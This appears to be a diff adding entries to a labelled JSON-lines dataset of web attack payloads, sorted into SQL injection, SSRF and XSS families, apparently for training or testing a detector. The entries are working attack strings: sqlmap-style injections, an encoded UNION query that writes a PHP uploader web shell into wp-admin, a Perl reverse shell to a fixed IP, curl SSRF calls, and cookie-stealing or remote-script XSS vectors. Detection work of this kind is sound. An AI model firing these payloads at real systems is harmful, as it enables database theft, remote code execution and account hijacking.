+{"value": "1%27%7C%7C%28SELECT%20char%2879%29%7C%7Cchar%2866%29%7C%7Cchar%2898%29%7C%7Cchar%2887%29%20FROM%20DUAL%20WHERE%203200%3D3200%20AND%209051%3D%28char%28113%29%7C%7Cchar%28106%29%7C%7Cchar%28122%29%7C%7Cchar%28120%29%7C%7Cchar%28113%29%7C%7C%28CASE%20WHEN%20%289051%3D9051%29%20THEN%20char%2849%29%20ELSE%20char%2848%29%20END%29%7C%7Cchar%28113%29%7C%7Cchar%28107%29%7C%7Cchar%28118%29%7C%7Cchar%28112%29%7C%7Cchar%28113%29%29%29%7C%7C%27", "family": "sql", "where": "query", "group": "sql'||(select char(0)||char(0)||char(0)||ch"}
+{"value": "1%20AND%20ROW%281757%2C9744%29%3E%28SELECT%20COUNT%28%2A%29%2CCONCAT%280x716a7a7871%2C%28SELECT%20%28ELT%281757%3D1757%2C1%29%29%29%2C0x716b767071%2CFLOOR%28RAND%280%29%2A2%29%29x%20FROM%20%28SELECT%203449%20UNION%20SELECT%202553%20UNION%20SELECT%203087%20UNION%20SELECT%208505%29a%20GROUP%20BY%20x%29", "family": "sql", "where": "query", "group": "sql(0,0)>(select count(*),concat(T,(select "}
+{"value": "1%20AND%20GTID_SUBSET%28CONCAT%280x716a7a7871%2C%28SELECT%20%28ELT%286319%3D6319%2C1%29%29%29%2C0x716b767071%29%2C6319%29%23%20lrku", "family": "sql", "where": "query", "group": "sql(concat(T,(select (elt(0=0,0))),T),0)# l"}
+{"value": "%28SELECT%20%28CASE%20WHEN%20%286229%3D1456%29%20THEN%206229%20ELSE%201%2F0%20END%29%20FROM%20SYSMASTER%3ASYSDUAL%29", "family": "sql", "where": "query", "group": "sql(select (case when (0=0) then 0 else 0/0"}
+{"value": "%28SELECT%204615%3D%28%27qjzxq%27%7C%7C%28SELECT%20CASE%204615%20WHEN%204615%20THEN%201%20ELSE%200%20END%20FROM%20RDB%24DATABASE%29%7C%7C%27qkvpq%27%29%29", "family": "sql", "where": "query", "group": "sql(select 0=('qjzxq'||(select case 0 when "}
+{"value": "1%29%20AND%20ELT%283189%3D3189%2C4456%29--%20skMf", "family": "sql", "where": "query", "group": "sql) and elt(0=0,0)-- skmf"}
+{"value": "1%29%20AND%20MAKE_SET%288632%3D8632%2C9950%29--%20uScV", "family": "sql", "where": "query", "group": "sql) and make_set(0=0,0)-- uscv"}
+{"value": "1%29%20AS%20kICd%20WHERE%204253%3D4253%20AND%209295%3D7201%16", "family": "sql", "where": "query", "group": "sql) as kicd where 0=0 and 0=0\u0016"}
+{"value": "-1337%29%20OR%208184%3DUTL_INADDR.GET_HOST_ADDRESS%28CHR%28113%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28120%29%7C%7CCHR%28113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%288184%3D8184%29%20THEN%201%20ELSE%200%20END%29%20FROM%20DUAL%29%7C%7CCHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29--%20oeeA", "family": "sql", "where": "query", "group": "sql) or 0=utl_inaddr.get_host_address(chr(0"}
+{"value": "1%29%29%20AND%20MAKE_SET%285841%3D4938%2C4938%29%20AND%20%28%287954%3D7954", "family": "sql", "where": "query", "group": "sql)) and make_set(0=0,0) and ((0=0"}
+{"value": "1%29%29%20AS%20sbcE%20WHERE%201813%3D1813%3BSELECT%20SLEEP%285%29%23", "family": "sql", "where": "query", "group": "sql)) as sbce where 0=0;select sleep(0)#"}
+{"value": "-3391%29%29%20OR%206638%3D7528%16", "family": "sql", "where": "query", "group": "sql)) or 0=0\u0016"}
+{"value": "-4552%29%29%20OR%20ELT%287598%3D4917%2C4917%29%20AND%20%28%285457%3D5457", "family": "sql", "where": "query", "group": "sql)) or elt(0=0,0) and ((0=0"}
+{"value": "1%29%29%29%3BSELECT%20PG_SLEEP%285%29%20AND%20%28%28%288223%3D8223", "family": "sql", "where": "query", "group": "sql)));select pg_sleep(0) and (((0=0"}
+{"value": "1%3BSELECT%20SLEEP%285%29--%20XPzq", "family": "sql", "where": "query", "group": "sql;select sleep(0)-- xpzq"}
+{"value": "1%60%20WHERE%209398%3D9398%3BSELECT%20PG_SLEEP%285%29--", "family": "sql", "where": "query", "group": "sql` where 0=0;select pg_sleep(0)--"}
+{"value": "1%60%29%20WHERE%202800%3D2800%20AND%205940%3D7620%16", "family": "sql", "where": "query", "group": "sql`) where 0=0 and 0=0\u0016"}
+{"value": "1%60%3D%601%60%20AND%209263%3D9263%20AND%20%601%60%3D%601", "family": "sql", "where": "query", "group": "sql`=`0` and 0=0 and `0`=`0"}
+{"value": "1%60%3D%601%60%20AND%20ELT%283329%3D5467%2C5467%29%20AND%20%601%60%3D%601", "family": "sql", "where": "query", "group": "sql`=`0` and elt(0=0,0) and `0`=`0"}
+{"value": "1%60%3D%601%60%3BSELECT%20SLEEP%285%29%20AND%20%601%60%3D%601", "family": "sql", "where": "query", "group": "sql`=`0`;select sleep(0) and `0`=`0"}
+{"value": "%7B\"refUrl\":%22%27%2C%28SELECT%201558%20FROM%20%28SELECT%20JSON_KEYS%28%28SELECT%20CONVERT%28%28SELECT%20CONCAT%280x71716b6271%2C%28SELECT%20%28ELT%281558%3D1558%2C1%29%29%29%2C0x7178766b71%29%29%20USING%20utf8%29%29%29%29x%29--%20\"%7D", "family": "sql", "where": "query", "group": "sql{\"refurl\":\"',(select 0 from (select json"}
+{"value": "%7B\"refUrl\":%27%20%28SELECT%20CHR%28113%29%7C%7CCHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%2898%29%7C%7CCHR%28113%29%7C%7C%28CASE%20WHEN%20%281875%3D1875%29%20THEN%20TO_NUMBER%281%29%20ELSE%20TO_NUMBER%280%29%20END%29%7C%7CCHR%28113%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%20FROM%20DUAL%29--%20\"%7D", "family": "sql", "where": "query", "group": "sql{\"refurl\":' (select chr(0)||chr(0)||chr("}
+{"value": "%7B\"refUrl\":-1022%27%20UNION%20ALL%20SELECT%200x3c3f7068700a69662028697373657428245f524551554553545b2275706c6f6164225d29297b246469723d245f524551554553545b2275706c6f6164446972225d3b6966202870687076657273696f6e28293c27342e312e3027297b2466696c653d24485454505f504f53545f46494c45535b2266696c65225d5b226e616d65225d3b406d6f76655f75706c6f616465645f66696c652824485454505f504f53545f46494c45535b2266696c65225d5b22746d705f6e616d65225d2c246469722e222f222e2466696c6529206f722064696528293b7d656c73657b2466696c653d245f46494c45535b2266696c65225d5b226e616d65225d3b406d6f76655f75706c6f616465645f66696c6528245f46494c45535b2266696c65225d5b22746d705f6e616d65225d2c246469722e222f222e2466696c6529206f722064696528293b7d4063686d6f6428246469722e222f222e2466696c652c30373535293b6563686f202246696c652075706c6f61646564223b7d656c7365207b6563686f20223c666f726d20616374696f6e3d222e245f5345525645525b225048505f53454c46225d2e22206d6574686f643d504f535420656e63747970653d6d756c7469706172742f666f726d2d646174613e3c696e70757420747970653d68696464656e206e616d653d4d41585f46494c455f53495a452076616c75653d313030303030303030303e3c623e73716c6d61702066696c652075706c6f616465723c2f623e3c62723e3c696e707574206e616d653d66696c6520747970653d66696c653e3c62723e746f206469726563746f72793a203c696e70757420747970653d74657874206e616d653d75706c6f61644469722076616c75653d2f7661722f617061636865322f6874646f63732f77702d61646d696e2f3e203c696e70757420747970653d7375626d6974206e616d653d75706c6f61642076616c75653d75706c6f61643e3c2f666f726d3e223b7d3f3e0a%2CNULL%2CNULL%2CNULL%20INTO%20DUMPFILE%20%27%2Fvar%2Fapache2%2Fhtdocs%2Fwp-admin%2Ftmpukggz.php%27--%20\"%7D", "family": "sql", "where": "query", "group": "sql{\"refurl\":-0' union all select T"}
+{"value": "field:exec:|+echo+\"use+Socket;$i=\"192.168.16.151\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i))))\">;S\");exec(\"/bin/sh+-i\");;\"+>+rev.pl:NULL:NULL", "family": "sql", "where": "query", "group": "sql| echo \"use socket;$i=\"0.0.0.0\";$p=0;soc"}
+{"value": "1%7C%7C%28SELECT%20bBaz%20WHERE%204985%3D4985%20AND%206606%3D3433%29%7C%7C", "family": "sql", "where": "query", "group": "sql||(select bbaz where 0=0 and 0=0)||"}
+{"value": "field:exec:curl+http://192.168.171.129:8000/:NULL:NULL", "family": "ssrf", "where": "query", "group": "ssrffield:exec:curl http://0.0.0.0:0/:null:n"}
+{"value": "field:exec:curl+http://192.168.171.129:8000:NULL:NULL", "family": "ssrf", "where": "query", "group": "ssrffield:exec:curl http://0.0.0.0:0:null:nu"}
+{"value": "http://192.168.171.129:80", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0"}
+{"value": "http%3A%2F%2F192.168.171.129%3A8000%2Finfo", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0/info"}
+{"value": "http%3A%2F%2F192.168.171.129%3A8000%2Fshell", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0/shell"}
+{"value": "http%3A%2F%2F192.168.171.129%3A8000%2Ftest", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0/test"}
+{"value": "http%3A%2F%2F192.168.171.129%3A8000%2Ftest2", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0/test0"}
+{"value": "\"-prompt(8)-\"", "family": "xss", "where": "query", "group": "xss\"-prompt(0)-\""}
+{"value": "\"<IMG onmouseover=\"alert('xxs')\">\"", "family": "xss", "where": "form", "group": "xss\"<img onmouseover=\"alert('xxs')\">\""}
+{"value": "\"<script x> alert(1) </script 1=2\"", "family": "xss", "where": "form", "group": "xss\"<script x> alert(0) </script 0=0\""}
+{"value": "\"><script>alert(0)</script>", "family": "xss", "where": "query", "group": "xss\"><script>alert(0)</script>"}
+{"value": "\"><STYLE>@import\"javascript:alert('XSS')\";</STYLE>", "family": "xss", "where": "query", "group": "xss\"><style>@import\"javascript:alert('xss')"}
+{"value": "\"\\\";alert('XSS');//\"", "family": "xss", "where": "form", "group": "xss\"\\\";alert('xss');//\""}
+{"value": "\"`'><script>\\xE2\\x80\\x80javascript:alert(1)</script>", "family": "xss", "where": "query", "group": "xss\"`'><script>\\xe0\\x0\\T:alert(0)</script>"}
+{"value": "\"`'><script>\\xE1\\xA0\\x8Ejavascript:alert(1)</script>", "family": "xss", "where": "query", "group": "xss\"`'><script>\\xe0\\xa0\\T:alert(0)</script>"}
+{"value": "\"`'><script>\\xF0\\x90\\x96\\x9Ajavascript:alert(1)</script>", "family": "xss", "where": "query", "group": "xss\"`'><script>\\xf0\\x0\\x0\\T:alert(0)</scrip"}
+{"value": "ondrag=\"alert(1)\">test</strong>", "family": "xss", "where": "query", "group": "xss\"alert(0)\">test</strong>"}
+{"value": "ondragend=\"alert(1)\">test</strong>", "family": "xss", "where": "query", "group": "xss\"alert(0)\">test</strong>"}
+{"value": "\"autofocus onfocus=alert(document.cookie)//\"", "family": "xss", "where": "form", "group": "xss\"autofocus onfocus=alert(document.cookie"}
+{"value": "\"onclick=prompt(8)><svg/onload=prompt(8)>\"@x.y", "family": "xss", "where": "query", "group": "xss\"onclick=prompt(0)><svg/onload=prompt(0)"}
+{"value": "'-prompt(8)-'", "family": "xss", "where": "query", "group": "xss'-prompt(0)-'"}
+{"value": "';alert(String", "family": "xss", "where": "query", "group": "xss';alert(string"}
+{"value": "field:exec:echo+'<script+src=https://host70.example/.testing/xss.js></script>'//+XXXXXXXXXXX:NULL:NULL", "family": "xss", "where": "query", "group": "xss'<script src=https://crowdshield.com/.te"}
+{"value": "onfocus=alert(1)></strike>", "family": "xss", "where": "query", "group": "xss(0)></strike>"}
+{"value": "onbeforedeactivate=alert(1)></strong><input", "family": "xss", "where": "query", "group": "xss(0)></strong><input"}
+{"value": "alert(String.fromCharCode(88,83,83))//\";alert(String.fromCharCode(88,83,83))//--", "family": "xss", "where": "query", "group": "xss(string.fromcharcode(0,0,0))//\";alert(st"}
+{"value": "gt;alert(\\\"XSS\\\");//", "family": "xss", "where": "query", "group": "xss;alert(\\\"xss\\\");//"}
+{"value": "field:exec:;echo+'<script>alert(1)</script>':NULL:NULL", "family": "xss", "where": "query", "group": "xss;echo '<script>alert(0)</script>':null:n"}
+{"value": "</textarea>'\"><script>alert(document.cookie)</script>", "family": "xss", "where": "query", "group": "xss</textarea>'\"><script>alert(document.coo"}
+{"value": "</TITLE><SCRIPT>alert(\"XSS\");</SCRIPT>", "family": "xss", "where": "query", "group": "xss</title><script>alert(\"xss\");</script>"}
+{"value": "<;/script>;<;script>;alert(1)<;/script>;", "family": "xss", "where": "query", "group": "xss<;/script>;<;script>;alert(0)<;/script>;"}
+{"value": "<;SCRIPT>;alert(';XSS';)<;/SCRIPT>;", "family": "xss", "where": "query", "group": "xss<;script>;alert(';xss';)<;/script>;"}
+{"value": "<;scrscriptipt>;alert(1)<;/scrscriptipt>;", "family": "xss", "where": "query", "group": "xss<;scrscriptipt>;alert(0)<;/scrscriptipt>"}
+{"value": "<<SCRIPT>%(payload)s//<</SCRIPT>", "family": "xss", "where": "query", "group": "xss<<script>%(payload)s//<</script>"}
+{"value": "<<SCRIPT>alert(ΓÇ£XSSΓÇ¥);//<</SCRIPT>", "family": "xss", "where": "query", "group": "xss<<script>alert(γç£xssγç¥);//<</script>"}
+{"value": "%3Ca%20onbeforecopy%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Fa%3E", "family": "xss", "where": "query", "group": "xss<a onbeforecopy=\"alert(0)\" contenteditab"}
+{"value": "%3Ca%20oncontextmenu%3D%22alert%281%29%22%3Etest%3C%2Fa%3E", "family": "xss", "where": "query", "group": "xss<a oncontextmenu=\"alert(0)\">test</a>"}
+{"value": "%3Ca%20ondblclick%3D%22alert%281%29%22%3Etest%3C%2Fa%3E", "family": "xss", "where": "query", "group": "xss<a ondblclick=\"alert(0)\">test</a>"}
+{"value": "%3Ca%20onfocusout=alert(1)%20tabindex=1%20id=x%3E%3C/a%3E%3Cinput%20autofocus%3E", "family": "xss", "where": "query", "group": "xss<a onfocusout=alert(0) tabindex=0 id=x><"}
+{"value": "%3Ca%20onkeypress%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Fa%3E", "family": "xss", "where": "query", "group": "xss<a onkeypress=\"alert(0)\" contenteditable"}
+{"value": "%3Cabbr%20draggable%3D%22true%22%20ondragleave%3D%22alert%281%29%22%3Etest%3C%2Fabbr%3E", "family": "xss", "where": "query", "group": "xss<abbr draggable=\"true\" ondragleave=\"aler"}
+{"value": "%3Cabbr%20draggable%3D%22true%22%20ondragstart%3D%22alert%281%29%22%3Etest%3C%2Fabbr%3E", "family": "xss", "where": "query", "group": "xss<abbr draggable=\"true\" ondragstart=\"aler"}
+{"value": "%3Cb%20id%3Dx%20tabindex%3D1%20ondeactivate%3Dalert%281%29%3E%3C%2Fb%3E%3Cinput%20id%3Dy%20autofocus%3E", "family": "xss", "where": "query", "group": "xss<b id=x tabindex=0 ondeactivate=alert(0)"}
+{"value": "%3Cb%20onmouseenter%3D%22alert%281%29%22%3Etest%3C%2Fb%3E", "family": "xss", "where": "query", "group": "xss<b onmouseenter=\"alert(0)\">test</b>"}
+{"value": "%3Cb%20onmouseleave%3D%22alert%281%29%22%3Etest%3C%2Fb%3E", "family": "xss", "where": "query", "group": "xss<b onmouseleave=\"alert(0)\">test</b>"}
+{"value": "%3Cbase%20onmouseout%3D%22alert%281%29%22%3Etest%3C%2Fbase%3E", "family": "xss", "where": "query", "group": "xss<base onmouseout=\"alert(0)\">test</base>"}
+{"value": "%3Cblockquote%20onmousedown%3D%22alert%281%29%22%3Etest%3C%2Fblockquote%3E", "family": "xss", "where": "query", "group": "xss<blockquote onmousedown=\"alert(0)\">test<"}
+{"value": "%3Cbody%20id%3Dx%20tabindex%3D1%20ondeactivate%3Dalert%281%29%3E%3C%2Fbody%3E%3Cinput%20id%3Dy%20autofocus%3E", "family": "xss", "where": "query", "group": "xss<body id=x tabindex=0 ondeactivate=alert"}
+{"value": "%3Cbody%20oncopy%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Fbody%3E", "family": "xss", "where": "query", "group": "xss<body oncopy=\"alert(0)\" contenteditable>"}
+{"value": "%3Cbody%20onpageshow%3Dalert%281%29%3E", "family": "xss", "where": "query", "group": "xss<body onpageshow=alert(0)>"}
+{"value": "%3Cbody%20onpaste%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Fbody%3E", "family": "xss", "where": "query", "group": "xss<body onpaste=\"alert(0)\" contenteditable"}
+{"value": "%3Cbr%20id%3Dx%20tabindex%3D1%20onfocusin%3Dalert%281%29%3E%3C%2Fbr%3E", "family": "xss", "where": "query", "group": "xss<br id=x tabindex=0 onfocusin=alert(0)><"}
+{"value": "%3Ciframe%20onblur%3Dalert%281%29%20id%3Dx%3E%3Cinput%20autofocus%3E", "family": "xss", "where": "query", "group": "xss<iframe onblur=alert(0) id=x><input auto"}
+{"value": "%3Ciframe%20onclick%3D%22alert%281%29%22%3Etest%3C%2Fiframe%3E", "family": "xss", "where": "query", "group": "xss<iframe onclick=\"alert(0)\">test</iframe>"}
+{"value": "%3Ciframe%20oncut%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Fiframe%3E", "family": "xss", "where": "query", "group": "xss<iframe oncut=\"alert(0)\" contenteditable"}
+{"value": "%3Cimg%20draggable%3D%22true%22%20ondragstart%3D%22alert%281%29%22%3Etest%3C%2Fimg%3E", "family": "xss", "where": "query", "group": "xss<img draggable=\"true\" ondragstart=\"alert"}
+{"value": "<img/src/onerror=prompt(8)>", "family": "xss", "where": "query", "group": "xss<img/src/onerror=prompt(0)>"}
+{"value": "%3Cinput%20autofocus%20onfocus%3Dalert%281%29%3E", "family": "xss", "where": "query", "group": "xss<input autofocus onfocus=alert(0)>"}
+{"value": "%3Ckeygen%20id=x%20onfocus=alert(1)%3E", "family": "xss", "where": "query", "group": "xss<keygen id=x onfocus=alert(0)>"}
+{"value": "%3Cmenu%20id%3Dx%20contextmenu%3Dx%20onshow%3Dalert%281%29%3Eright%20click%20me%21", "family": "xss", "where": "query", "group": "xss<menu id=x contextmenu=x onshow=alert(0)"}
+{"value": "%3Cmeta%20onkeyup%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Fmeta%3E", "family": "xss", "where": "query", "group": "xss<meta onkeyup=\"alert(0)\" contenteditable"}
+{"value": "%3Cnoscript%20onclick%3D%22alert%281%29%22%3Etest%3C%2Fnoscript%3E", "family": "xss", "where": "query", "group": "xss<noscript onclick=\"alert(0)\">test</noscr"}
+{"value": "%3Cnoscript%20ondblclick%3D%22alert%281%29%22%3Etest%3C%2Fnoscript%3E", "family": "xss", "where": "query", "group": "xss<noscript ondblclick=\"alert(0)\">test</no"}
+{"value": "%3Cnoscript%20onmouseleave%3D%22alert%281%29%22%3Etest%3C%2Fnoscript%3E", "family": "xss", "where": "query", "group": "xss<noscript onmouseleave=\"alert(0)\">test</"}
+{"value": "%3Coptgroup%20onmouseover%3D%22alert%281%29%22%3Etest%3C%2Foptgroup%3E", "family": "xss", "where": "query", "group": "xss<optgroup onmouseover=\"alert(0)\">test</o"}
+{"value": "%3Coptgroup%20onpaste%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Foptgroup%3E", "family": "xss", "where": "query", "group": "xss<optgroup onpaste=\"alert(0)\" contentedit"}
+{"value": "%3Coutput%20onpaste%3D%22alert%281%29%22%20contenteditable%3Etest%3C%2Foutput%3E", "family": "xss", "where": "query", "group": "xss<output onpaste=\"alert(0)\" contenteditab"}
+{"value": "%3Cp%20onmouseup%3D%22alert%281%29%22%3Etest%3C%2Fp%3E", "family": "xss", "where": "query", "group": "xss<p onmouseup=\"alert(0)\">test</p>"}
+{"value": "%3Cparam%20ondblclick%3D%22alert%281%29%22%3Etest%3C%2Fparam%3E", "family": "xss", "where": "query", "group": "xss<param ondblclick=\"alert(0)\">test</param"}
+{"value": "%3Cprogress%20onclick%3D%22alert%281%29%22%3Etest%3C%2Fprogress%3E", "family": "xss", "where": "query", "group": "xss<progress onclick=\"alert(0)\">test</progr"}
+{"value": "%3Crtc%20onmouseup%3D%22alert%281%29%22%3Etest%3C%2Frtc%3E", "family": "xss", "where": "query", "group": "xss<rtc onmouseup=\"alert(0)\">test</rtc>"}
+{"value": "%3Cscript%20id%3Dx%20tabindex%3D1%20onfocusin%3Dalert%281%29%3E%3C%2Fscript%3E", "family": "xss", "where": "query", "group": "xss<script id=x tabindex=0 onfocusin=alert("}
+{"value": "<script>%(payload)s</script>", "family": "xss", "where": "query", "group": "xss<script>%(payload)s</script>"}
+{"value": "<script>a=/XSS/\\ndocument.vulnerable=true;</script>", "family": "xss", "where": "query", "group": "xss<script>a=/xss/\\ndocument.vulnerable=tru"}
+{"value": "%253cscript%253ealert(1)%253c/script%253e", "family": "xss", "where": "query", "group": "xss<script>alert(0)</script>"}
+{"value": "<script\\x0Ctype=\"text/javascript\">javascript:alert(1);</script>", "family": "xss", "where": "query", "group": "xss<script\\x0ctype=\"text/javascript\">javasc"}
+{"value": "<script\\x09type=\"text/javascript\">javascript:alert(1);</script>", "family": "xss", "where": "query", "group": "xss<script\\x0type=\"text/javascript\">javascr"}
+{"value": "%3Cselect%20onblur%3Dalert%281%29%20id%3Dx%3E%3C%2Fselect%3E%3Cinput%20autofocus%3E", "family": "xss", "where": "query", "group": "xss<select onblur=alert(0) id=x></select><i"}
+{"value": "%3Cselect%20ondblclick%3D%22alert%281%29%22%3Etest%3C%2Fselect%3E", "family": "xss", "where": "query", "group": "xss<select ondblclick=\"alert(0)\">test</sele"}
+{"value": "%3Cstrike%20onclick%3D%22alert%281%29%22%3Etest%3C%2Fstrike%3E", "family": "xss", "where": "query", "group": "xss<strike onclick=\"alert(0)\">test</strike>"}
+{"value": "%3Cstyle%20onclick%3D%22alert%281%29%22%3Etest%3C%2Fstyle%3E", "family": "xss", "where": "query", "group": "xss<style onclick=\"alert(0)\">test</style>"}
+{"value": "%3Cstyle%3E%3Atarget%20%7Btransform%3A%20rotate%28180deg%29%3B%7D%3C%2Fstyle%3E%3Cinput%20id%3Dx%20style%3D%22transition%3Atransform%202s%22%20ontransitionrun%3Dalert%281%29%3E%3C%2Finput%3E", "family": "xss", "where": "query", "group": "xss<style>:target {transform: rotate(0deg);"}
+{"value": "<svG/x=\">\"/oNloaD=confirm()//", "family": "xss", "where": "query", "group": "xss<svg/x=\">\"/onload=confirm()//"}
+{"value": "<~/XSS/*-*/STYLE=xss:e/**/xpression(alert('XSS'))>", "family": "xss", "where": "query", "group": "xss<~/xss/*-*/style=xss:e/**/xpression(aler"}
+{"value": ">\"><script>alert(\"XSS\")</script>", "family": "xss", "where": "query", "group": "xss>\"><script>alert(\"xss\")</script>"}
+{"value": "%5C%3Ca%20onmouseover%3D%22alert%28document.cookie%29%22%5C%3Exxs%20link%5C%3C%2Fa%5C%3E", "family": "xss", "where": "query", "group": "xss\\<a onmouseover=\"alert(document.cookie)\""}
+{"value": "alert%601%60", "family": "xss", "where": "query", "group": "xss`0`"}
